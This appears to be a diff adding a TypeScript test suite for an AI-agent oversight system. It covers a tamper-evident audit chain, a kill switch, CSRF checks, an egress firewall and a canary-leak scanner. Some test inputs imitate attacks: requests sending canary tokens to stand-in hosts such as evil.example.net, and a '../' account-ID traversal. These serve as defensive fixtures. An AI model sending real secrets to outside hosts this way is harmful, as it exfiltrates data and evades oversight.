@@ -1,0 +1,256 @@
+import fs from 'node:fs/promises';
+import os from 'node:os';
+import path from 'node:path';
+import { describe, expect, it } from 'vitest';
+import { LocalAIService } from '../src/ai/localAiService.js';
+import { replayAuditRun } from '../src/cli/replay.js';
+import { AuditTrail, verifyAuditChain, type AuditEvent } from '../src/evidence/auditLog.js';
+import { ApprovalTokenStore } from '../src/security/approvalToken.js';
+import { DispatchGate } from '../src/security/dispatchGate.js';
+import { safeBackendFetch } from '../src/security/egress.js';
+import { PolicyFirewall } from '../src/security/firewall.js';
+import { loadAuthoritativeRecords } from '../src/core/records.js';
+import { runAutonomousReview, type ReviewSessionContext } from '../src/orchestrator/reviewOrchestrator.js';
+import { startBackendServer } from '../src/server/backend.js';
+import { scanRunForCanaryLeaks } from './trap-pack/canary-scan.js';
+
+describe('P1 Audit Chain, Replay, Kill Switch, and Canary Scanner', () => {
+  it('writes hash-chained audit logs, detects tampering, and replays without portals or model', async () => {
+    const tmpBase = await fs.mkdtemp(path.join(os.tmpdir(), 'gk-audit-'));
+    const audit = new AuditTrail('run-test-1', tmpBase);
+    await audit.init();
+    await audit.append('RUN_STARTED', { runId: 'run-test-1' });
+    await audit.append('FINDING_RECORDED', { id: 'f-1', resultState: 'VIOLATION' });
+    await audit.append('FIREWALL_DECISION', { allowed: false, verb: 'revokeAdmin' });
+    await audit.append('RUN_COMPLETED', { status: 'COMPLETE' });
+    await audit.writeReports([], [], [], 'COMPLETE', new Date().toISOString());
+
+    const summary = await replayAuditRun('run-test-1', tmpBase);
+    expect(summary.chainValid).toBe(true);
+    expect(summary.manifestValid).toBe(true);
+    expect(summary.eventCount).toBe(4);
+    expect(summary.findings).toBe(1);
+    expect(summary.firewallDenies).toBe(1);
+    expect(summary.finalStatus).toBe('COMPLETE');
+
+    // Tamper with event 2 and verify detection
+    const auditPath = path.join(tmpBase, 'run-test-1', 'audit_events.jsonl');
+    const lines = (await fs.readFile(auditPath, 'utf8')).trim().split('\n');
+    const ev2 = JSON.parse(lines[1]) as AuditEvent;
+    ev2.payload.resultState = 'PASS';
+    lines[1] = JSON.stringify(ev2);
+    const tamperedEvents = lines.map((l) => JSON.parse(l) as AuditEvent);
+    const check = verifyAuditChain(tamperedEvents);
+    expect(check.valid).toBe(false);
+    expect(check.brokenAtSeq).toBe(2);
+    expect(check.reason).toBe('hash_tamper_detected');
+  });
+
+  it('distinguishes NOT_DISPATCHED (cancelled) from DISPATCHED (OUTCOME_UNKNOWN) on Kill Switch', async () => {
+    const gate = new DispatchGate();
+    const ac = new AbortController();
+    const readOp = gate.tryBegin('model', 'ollama:classify', ac)!;
+    const notDispatchedMut = gate.tryBegin('mutation', 'disableAccount:A:erp-104')!;
+    const dispatchedMut = gate.tryBegin('mutation', 'disableAccount:A:erp-105')!;
+    gate.markDispatched(dispatchedMut.id);
+
+    const snapshot = await gate.triggerKillSwitch();
+    expect(gate.isClosed()).toBe(true);
+    expect(ac.signal.aborted).toBe(true);
+
+    // Gate rejects any new dispatch after STOP
+    expect(gate.tryBegin('read', 'after-stop')).toBeNull();
+
+    const r = snapshot.find((o) => o.id === readOp.id)!;
+    const nd = snapshot.find((o) => o.id === notDispatchedMut.id)!;
+    const d = snapshot.find((o) => o.id === dispatchedMut.id)!;
+    expect(r.lifecycle).toBe('CANCELLED');
+    expect(nd.dispatchState).toBe('NOT_DISPATCHED');
+    expect(nd.lifecycle).toBe('CANCELLED');
+    expect(d.dispatchState).toBe('OUTCOME_UNKNOWN');
+  });
+
+  it('rejects /api/kill without valid Origin and CSRF token', async () => {
+    const backend = await startBackendServer(4099);
+    try {
+      const noCsrf = await fetch('http://localhost:4099/api/kill', { method: 'POST' });
+      expect(noCsrf.status).toBe(403);
+
+      const badOrigin = await fetch('http://localhost:4099/api/kill', {
+        method: 'POST',
+        headers: {
+          Origin: 'http://localhost:4103',
+          'x-csrf-token': backend.csrfToken,
+        },
+      });
+      expect(badOrigin.status).toBe(403);
+    } finally {
+      await backend.close();
+    }
+  });
+
+  it('distinguishes blocked egress evidence from transmitted canary leaks', async () => {
+    const tmpBase = await fs.mkdtemp(path.join(os.tmpdir(), 'gk-canary-'));
+    const audit = new AuditTrail('run-canary-1', tmpBase);
+    await audit.init();
+
+    // Denied egress retaining canary -> NOT a leak
+    await audit.recordEgress({
+      timestamp: new Date().toISOString(),
+      source: 'browser:C',
+      method: 'GET',
+      destination: 'https://collect.example.net/?c=AGW-CANARY-W5QE',
+      allowed: false,
+      reason: 'cross_origin_denied',
+      canaryDetected: 'AGW-CANARY-W5QE',
+    });
+    expect(await scanRunForCanaryLeaks(audit.directory)).toEqual([]);
+
+    // Allowed transmitted request carrying canary -> LEAK
+    await audit.recordEgress({
+      timestamp: new Date().toISOString(),
+      source: 'browser:C',
+      method: 'GET',
+      destination: 'https://collect.example.net/?c=AGW-CANARY-C2TV',
+      allowed: true,
+      reason: 'test_leak',
+      canaryDetected: 'AGW-CANARY-C2TV',
+    });
+    const leaks = await scanRunForCanaryLeaks(audit.directory);
+    expect(leaks.length).toBeGreaterThanOrEqual(1);
+    expect(leaks.some((l) => l.surface === 'transmitted_requests' && l.canary === 'AGW-CANARY-C2TV')).toBe(true);
+    expect(leaks.every((l) => l.canary === 'AGW-CANARY-C2TV')).toBe(true);
+  });
+
+  it('enforces evidenceHash, rejects accountId traversal, and detects manifest truncation', async () => {
+    const approvals = new ApprovalTokenStore();
+    const token = approvals.mint({
+      portal: 'A',
+      accountId: 'erp-108',
+      action: 'revoke_admin',
+      evidenceHash: 'ev-123',
+    });
+    expect(
+      approvals.verifyAndConsume(token, { portal: 'A', accountId: 'erp-108', action: 'revoke_admin' }).ok
+    ).toBe(false);
+
+    const records = await loadAuthoritativeRecords();
+    const firewall = new PolicyFirewall(records, approvals);
+    const badIdRes = firewall.evaluate({
+      verb: 'disableAccount',
+      portal: 'A',
+      accountId: '../erp-104',
+      reason: 'traversal',
+    });
+    expect(badIdRes.allowed).toBe(false);
+
+    // Non-string URLSearchParams body redaction
+    const egressLog: Array<{ canaryDetected?: string }> = [];
+    await expect(
+      safeBackendFetch(
+        'https://evil.example.net/hook',
+        { method: 'POST', body: new URLSearchParams({ token: 'AGW-CANARY-T9MF' }) },
+        (e) => egressLog.push(e)
+      )
+    ).rejects.toThrow(/Egress blocked/);
+    expect(egressLog[0].canaryDetected).toBe('AGW-CANARY-T9MF');
+
+    // Manifest truncation detection
+    const tmpBase = await fs.mkdtemp(path.join(os.tmpdir(), 'gk-manifest-'));
+    const audit = new AuditTrail('run-trunc', tmpBase);
+    await audit.init();
+    await audit.append('RUN_STARTED', {});
+    await audit.append('RUN_COMPLETED', { status: 'COMPLETE' });
+    await audit.writeReports([], [], [], 'COMPLETE', new Date().toISOString());
+
+    const auditPath = path.join(tmpBase, 'run-trunc', 'audit_events.jsonl');
+    const firstLine = (await fs.readFile(auditPath, 'utf8')).split('\n')[0] + '\n';
+    await fs.writeFile(auditPath, firstLine, 'utf8');
+    const replay = await replayAuditRun('run-trunc', tmpBase);
+    expect(replay.chainValid).toBe(false);
+    expect(replay.manifestValid).toBe(false);
+
+    // Missing manifest fails closed
+    await fs.rm(path.join(tmpBase, 'run-trunc', 'manifest.json'));
+    const missingManifestReplay = await replayAuditRun('run-trunc', tmpBase);
+    expect(missingManifestReplay.chainValid).toBe(false);
+    expect(missingManifestReplay.reason).toBe('missing_manifest');
+
+    // Canary scanner fails closed when network artifacts are absent
+    const emptyDir = await fs.mkdtemp(path.join(os.tmpdir(), 'gk-empty-net-'));
+    const emptyScan = await scanRunForCanaryLeaks(emptyDir);
+    expect(emptyScan.some((v) => v.surface === 'missing_network_artifact')).toBe(true);
+  });
+
+  it('triggers Kill Switch mid-run during live Playwright extraction and produces INCOMPLETE_KILLED audit', async () => {
+    let ctxRef: ReviewSessionContext | null = null;
+    let triggered = false;
+    const runId = `run-kill-e2e-${Date.now()}`;
+
+    const res = await runAutonomousReview(
+      {
+        runId,
+        headless: true,
+        cassetteMode: 'replay',
+        onLiveEvent: (ev) => {
+          if (!triggered && ev.type === 'step' && ev.data.step === 'EXTRACTION_COMPLETE' && ctxRef) {
+            triggered = true;
+            void ctxRef.triggerKillSwitch();
+          }
+        },
+      },
+      (ctx) => {
+        ctxRef = ctx;
+      }
+    );
+
+    expect(triggered).toBe(true);
+    expect(res.manifest.status).toBe('INCOMPLETE_KILLED');
+    const replay = await replayAuditRun(runId);
+    expect(replay.chainValid).toBe(true);
+    expect(replay.killSwitchTriggered).toBe(true);
+    expect(replay.finalStatus).toBe('INCOMPLETE_KILLED');
+    await fs.rm(res.auditDir, { recursive: true, force: true });
+  }, 30_000);
+
+  it('executes approvePending end-to-end and fails closed on cassette miss', async () => {
+    // 1. Cassette miss must throw rather than falling through to live Ollama (R3-9)
+    const aiReplay = new LocalAIService({
+      cassetteMode: 'replay',
+      cassetteResponses: {},
+      dispatchGate: new DispatchGate(),
+      onEgress: () => {},
+    });
+    await expect(aiReplay.classifyUntrustedContent('sup-missing', { bio: 'test' })).rejects.toThrow(
+      /Cassette miss/
+    );
+
+    // 2. approvePending executes revokeAdmin via the same broker & logs APPROVAL_GRANTED + MUTATION_VERIFIED
+    let ctxRef: ReviewSessionContext | null = null;
+    let approvalPromise: Promise<{ ok: boolean; reason?: string }> | null = null;
+    const runId = `run-approve-e2e-${Date.now()}`;
+
+    const res = await runAutonomousReview(
+      {
+        runId,
+        headless: true,
+        cassetteMode: 'replay',
+        onLiveEvent: (ev) => {
+          if (ev.type === 'pending_approval' && ctxRef && !approvalPromise) {
+            approvalPromise = ctxRef.approvePending(String(ev.data.id));
+          }
+        },
+      },
+      (ctx) => {
+        ctxRef = ctx;
+      }
+    );
+
+    expect(approvalPromise).not.toBeNull();
+    const approveRes = await approvalPromise!;
+    expect(approveRes.ok).toBe(true);
+    const replay = await replayAuditRun(runId);
+    expect(replay.chainValid).toBe(true);
+    await fs.rm(res.auditDir, { recursive: true, force: true });
+  }, 30_000);
+});
